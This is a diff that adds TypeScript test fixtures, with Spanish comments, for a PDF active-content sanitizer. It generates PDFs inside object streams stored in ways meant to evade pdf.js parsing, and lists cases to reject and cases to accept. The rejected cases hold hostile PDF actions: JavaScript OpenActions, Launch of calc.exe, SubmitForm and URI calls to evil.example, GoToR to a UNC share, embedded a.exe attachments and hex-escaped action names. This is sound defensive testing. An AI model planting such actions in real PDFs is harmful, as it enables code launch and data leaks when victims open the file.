@@ -147,3 +147,120 @@ export function manyFlateStreams(count: number, size: number): Buffer {
   parts.push(Buffer.from('trailer\n<< /Root 1 0 R >>\n%%EOF\n', 'latin1'));
   return Buffer.concat(parts);
 }
+
+/**
+ * Segunda pasada del revisor del PR #284: cómo va guardado el flujo de objetos que lleva el catálogo.
+ * - `flate`: `FlateDecode` común;
+ * - `image`: con `/Subtype /Image` en el diccionario (pdf.js no mira `/Subtype` en un flujo de objetos);
+ * - `comment`: un comentario entre `>>` y `stream` (pdf.js saltea los comentarios);
+ * - `hexflate`: dos filtros encadenados (`[/ASCIIHexDecode /FlateDecode]`);
+ * - `plain`: sin comprimir.
+ */
+export type ObjectStreamMode = 'flate' | 'image' | 'comment' | 'hexflate' | 'plain';
+export const OBJECT_STREAM_MODES: readonly ObjectStreamMode[] = ['flate', 'image', 'comment', 'hexflate', 'plain'];
+
+/** PDF 1.7 con todos los objetos dados dentro de un flujo de objetos (el 100) y tabla de referencias en flujo (el 101). */
+export function objectStreamDocument(objs: Array<[number, string]>, mode: ObjectStreamMode = 'flate'): Buffer {
+  let header = '';
+  let body = '';
+  const offsets: number[] = [];
+  for (const [, text] of objs) {
+    offsets.push(body.length);
+    body += `${text}\n`;
+  }
+  objs.forEach(([n], i) => {
+    header += `${n} ${offsets[i]} `;
+  });
+  header += '\n';
+  const raw = Buffer.from(header + body, 'latin1');
+  const first = Buffer.byteLength(header, 'latin1');
+  const deflated = deflateSync(raw);
+  let data: Buffer = deflated;
+  let filter = '/Filter /FlateDecode';
+  if (mode === 'hexflate') {
+    data = Buffer.from(`${deflated.toString('hex')}>`, 'latin1');
+    filter = '/Filter [/ASCIIHexDecode /FlateDecode]';
+  } else if (mode === 'plain') {
+    data = raw;
+    filter = '';
+  }
+  const extra = mode === 'image' ? ' /Subtype /Image' : '';
+  const separator = mode === 'comment' ? ' %c\n' : '\n';
+  let pdf: Buffer = Buffer.from('%PDF-1.7\n%\xe2\xe3\xcf\xd3\n', 'latin1');
+  const objectStreamAt = pdf.length;
+  pdf = Buffer.concat([
+    pdf,
+    Buffer.from(`100 0 obj\n<< /Type /ObjStm /N ${objs.length} /First ${first} /Length ${data.length} ${filter}${extra} >>${separator}stream\n`, 'latin1'),
+    data,
+    Buffer.from('\nendstream\nendobj\n', 'latin1'),
+  ]);
+  const xrefAt = pdf.length;
+  const max = Math.max(...objs.map(([n]) => n), 101);
+  const entry = (type: number, a: number, b: number) => {
+    const e = Buffer.alloc(7);
+    e[0] = type;
+    e.writeUInt32BE(a, 1);
+    e.writeUInt16BE(b, 5);
+    return e;
+  };
+  const entries: Buffer[] = [];
+  for (let n = 0; n <= max; n++) {
+    const index = objs.findIndex(([m]) => m === n);
+    if (n === 0) entries.push(entry(0, 0, 65535));
+    else if (index >= 0) entries.push(entry(2, 100, index));
+    else if (n === 100) entries.push(entry(1, objectStreamAt, 0));
+    else if (n === 101) entries.push(entry(1, xrefAt, 0));
+    else entries.push(entry(0, 0, 0));
+  }
+  const xref = Buffer.concat(entries);
+  return Buffer.concat([
+    pdf,
+    Buffer.from(`101 0 obj\n<< /Type /XRef /Size ${max + 1} /W [1 4 2] /Root 1 0 R /Length ${xref.length} >>\nstream\n`, 'latin1'),
+    xref,
+    Buffer.from(`\nendstream\nendobj\nstartxref\n${xrefAt}\n%%EOF\n`, 'latin1'),
+  ]);
+}
+
+const pagesWith = (annots = '', pageExtra = ''): Array<[number, string]> => [
+  [2, '<< /Type /Pages /Kids [3 0 R] /Count 1 >>'],
+  [3, `<< /Type /Page /Parent 2 0 R /MediaBox [0 0 200 200]${annots ? ` /Annots [${annots}]` : ''}${pageExtra} >>`],
+];
+
+/**
+ * Los casos de contenido activo de la segunda pasada del revisor (`harness2/gen.cjs`), más los propios: cada uno es la
+ * lista de objetos de un documento. `expected` es la causa con que se rechaza.
+ */
+export const ACTIVE_CASES: Record<string, { objs: Array<[number, string]>; expected: 'actions' | 'attachments' | 'xfa' | 'unverifiable' }> = {
+  js_openaction: { objs: [[1, '<< /Type /Catalog /Pages 2 0 R /OpenAction << /S /JavaScript /JS (app.alert\\(1\\)) >> >>'], ...pagesWith()], expected: 'actions' },
+  launch_openaction: { objs: [[1, '<< /Type /Catalog /Pages 2 0 R /OpenAction << /S /Launch /F (calc.exe) >> >>'], ...pagesWith()], expected: 'actions' },
+  gotor_openaction: { objs: [[1, '<< /Type /Catalog /Pages 2 0 R /OpenAction << /S /GoToR /F (\\\\\\\\evil\\\\share\\\\x.pdf) /D [0 /Fit] >> >>'], ...pagesWith()], expected: 'actions' },
+  submit_openaction: { objs: [[1, '<< /Type /Catalog /Pages 2 0 R /OpenAction << /S /SubmitForm /F << /FS /URL /F (http://evil.example/x) >> >> >>'], ...pagesWith()], expected: 'actions' },
+  uri_openaction: { objs: [[1, '<< /Type /Catalog /Pages 2 0 R /OpenAction << /S /URI /URI (http://evil.example/) >> >>'], ...pagesWith()], expected: 'actions' },
+  named_openaction: { objs: [[1, '<< /Type /Catalog /Pages 2 0 R /OpenAction << /S /Named /N /Print >> >>'], ...pagesWith()], expected: 'actions' },
+  page_aa_launch: { objs: [[1, '<< /Type /Catalog /Pages 2 0 R >>'], ...pagesWith('', ' /AA << /O << /S /Launch /F (calc.exe) >> >>')], expected: 'actions' },
+  page_aa_uri: { objs: [[1, '<< /Type /Catalog /Pages 2 0 R >>'], ...pagesWith('', ' /AA << /O << /S /URI /URI (https://example.com/) >> >>')], expected: 'actions' },
+  catalog_aa_js: { objs: [[1, '<< /Type /Catalog /Pages 2 0 R /AA << /WC << /S /JavaScript /JS (app.alert\\(2\\)) >> >> >>'], ...pagesWith()], expected: 'actions' },
+  link_launch: { objs: [[1, '<< /Type /Catalog /Pages 2 0 R >>'], ...pagesWith('4 0 R'), [4, '<< /Type /Annot /Subtype /Link /Rect [0 0 100 100] /A << /S /Launch /F (calc.exe) >> >>']], expected: 'actions' },
+  link_gotor: { objs: [[1, '<< /Type /Catalog /Pages 2 0 R >>'], ...pagesWith('4 0 R'), [4, '<< /Type /Annot /Subtype /Link /Rect [0 0 100 100] /A << /S /GoToR /F (other.pdf) /D [0 /Fit] >> >>']], expected: 'actions' },
+  link_uri_file: { objs: [[1, '<< /Type /Catalog /Pages 2 0 R >>'], ...pagesWith('4 0 R'), [4, '<< /Type /Annot /Subtype /Link /Rect [0 0 100 100] /A << /S /URI /URI (file:///C:/Windows/calc.exe) >> >>']], expected: 'actions' },
+  link_aa_uri: { objs: [[1, '<< /Type /Catalog /Pages 2 0 R >>'], ...pagesWith('4 0 R'), [4, '<< /Type /Annot /Subtype /Link /Rect [0 0 100 100] /AA << /E << /S /URI /URI (https://example.com/) >> >> >>']], expected: 'actions' },
+  action_next_chain: { objs: [[1, '<< /Type /Catalog /Pages 2 0 R >>'], ...pagesWith('4 0 R'), [4, '<< /Type /Annot /Subtype /Link /Rect [0 0 100 100] /A << /S /GoTo /D [3 0 R /Fit] /Next << /S /Launch /F (calc.exe) >> >> >>']], expected: 'actions' },
+  action_type_by_reference: { objs: [[1, '<< /Type /Catalog /Pages 2 0 R /OpenAction << /S 5 0 R /F (calc.exe) >> >>'], ...pagesWith(), [5, '/Launch']], expected: 'unverifiable' },
+  widget_submit: { objs: [[1, '<< /Type /Catalog /Pages 2 0 R /AcroForm << /Fields [4 0 R] >> >>'], ...pagesWith('4 0 R'), [4, '<< /Type /Annot /Subtype /Widget /FT /Btn /Ff 65536 /T (b) /Rect [0 0 100 100] /A << /S /SubmitForm /F << /FS /URL /F (http://evil.example/x) >> >> >>']], expected: 'actions' },
+  widget_js: { objs: [[1, '<< /Type /Catalog /Pages 2 0 R /AcroForm << /Fields [4 0 R] >> >>'], ...pagesWith('4 0 R'), [4, '<< /Type /Annot /Subtype /Widget /FT /Tx /T (t) /Rect [0 0 100 100] /AA << /K << /S /JavaScript /JS (1) >> >> >>']], expected: 'actions' },
+  names_embedded: { objs: [[1, '<< /Type /Catalog /Pages 2 0 R /Names << /EmbeddedFiles << /Names [(a.exe) 4 0 R] >> >> >>'], ...pagesWith(), [4, '<< /Type /Filespec /F (a.exe) /EF << /F 5 0 R >> >>']], expected: 'attachments' },
+  names_js: { objs: [[1, '<< /Type /Catalog /Pages 2 0 R /Names << /JavaScript << /Names [(x) << /S /JavaScript /JS (app.alert\\(3\\)) >>] >> >> >>'], ...pagesWith()], expected: 'actions' },
+  xfa: { objs: [[1, '<< /Type /Catalog /Pages 2 0 R /AcroForm << /Fields [] /XFA [(template) 4 0 R] >> >>'], ...pagesWith(), [4, '<< /Length 0 >>']], expected: 'xfa' },
+  fileattach_annot: { objs: [[1, '<< /Type /Catalog /Pages 2 0 R >>'], ...pagesWith('4 0 R'), [4, '<< /Type /Annot /Subtype /FileAttachment /Rect [0 0 10 10] /FS << /Type /Filespec /F (a.txt) >> >>']], expected: 'attachments' },
+  escaped_names: { objs: [[1, '<< /Type /Catalog /Pages 2 0 R /OpenAction << /S /Lau#6Ech /F (calc.exe) >> >>'], ...pagesWith()], expected: 'actions' },
+};
+
+/** Documentos sin nada activo que tienen que pasar: destinos internos, enlaces web y estructura etiquetada. */
+export const INERT_CASES: Record<string, Array<[number, string]>> = {
+  plain: [[1, '<< /Type /Catalog /Pages 2 0 R >>'], ...pagesWith()],
+  goto_openaction: [[1, '<< /Type /Catalog /Pages 2 0 R /OpenAction << /S /GoTo /D [3 0 R /Fit] >> >>'], ...pagesWith()],
+  dest_openaction: [[1, '<< /Type /Catalog /Pages 2 0 R /OpenAction [3 0 R /Fit] >>'], ...pagesWith()],
+  link_https: [[1, '<< /Type /Catalog /Pages 2 0 R >>'], ...pagesWith('4 0 R'), [4, '<< /Type /Annot /Subtype /Link /Rect [0 0 100 100] /A << /S /URI /URI (https://www.example.com/recibo) >> >>']],
+  link_goto: [[1, '<< /Type /Catalog /Pages 2 0 R >>'], ...pagesWith('4 0 R'), [4, '<< /Type /Annot /Subtype /Link /Rect [0 0 100 100] /A << /S /GoTo /D [3 0 R /Fit] >> >>']],
+  tagged: [[1, '<< /Type /Catalog /Pages 2 0 R /StructTreeRoot 5 0 R /MarkInfo << /Marked true >> >>'], ...pagesWith('', ' /Group << /S /Transparency /CS /DeviceRGB >>'), [5, '<< /Type /StructTreeRoot /K [6 0 R] >>'], [6, '<< /Type /StructElem /S /P /Title (texto con /JavaScript y /Launch escritos) >>']],
+};
